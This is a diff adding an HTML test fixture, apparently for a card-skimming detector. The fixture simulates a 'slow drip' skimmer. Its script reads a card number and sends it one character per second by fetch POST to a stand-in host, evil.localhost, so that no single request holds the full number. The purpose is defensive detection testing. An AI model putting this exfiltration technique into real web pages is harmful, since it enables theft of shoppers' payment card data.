@@ -1,0 +1,36 @@
+<!doctype html>
+<!-- SYNTHETIC TEST FIXTURE — localhost only. Not a real skimmer. -->
+<!-- Purpose: exercise CardGuard rule B14 (T14). Technique: slow-drip exfil —
+     one character every second over 16 requests, no request ever holds a
+     complete PAN. Blast radius: none. -->
+<html lang="en">
+  <head><meta charset="utf-8" /><title>T14 slow drip</title></head>
+  <body>
+    <label for="card">Card number</label>
+    <input id="card" autocomplete="cc-number" inputmode="numeric" maxlength="19" />
+    <button id="go" type="button">Run</button>
+    <script>
+      const params = new URLSearchParams(location.search);
+      window.__cgReady = true;
+      document.getElementById("go").addEventListener("click", () => {
+        const pan = params.get("pan") ?? document.getElementById("card").value;
+        const started = Date.now();
+        let index = 0;
+        const timer = setInterval(() => {
+          if (index >= pan.length) {
+            clearInterval(timer);
+            window.__cgSettled = { started };
+            return;
+          }
+          void fetch(`http://evil.localhost:8080/t14/${index}`, {
+            method: "POST",
+            mode: "no-cors",
+            body: pan[index],
+            headers: { "x-cardguard-channel": "t14" },
+          });
+          index += 1;
+        }, 1_000);
+      });
+    </script>
+  </body>
+</html>
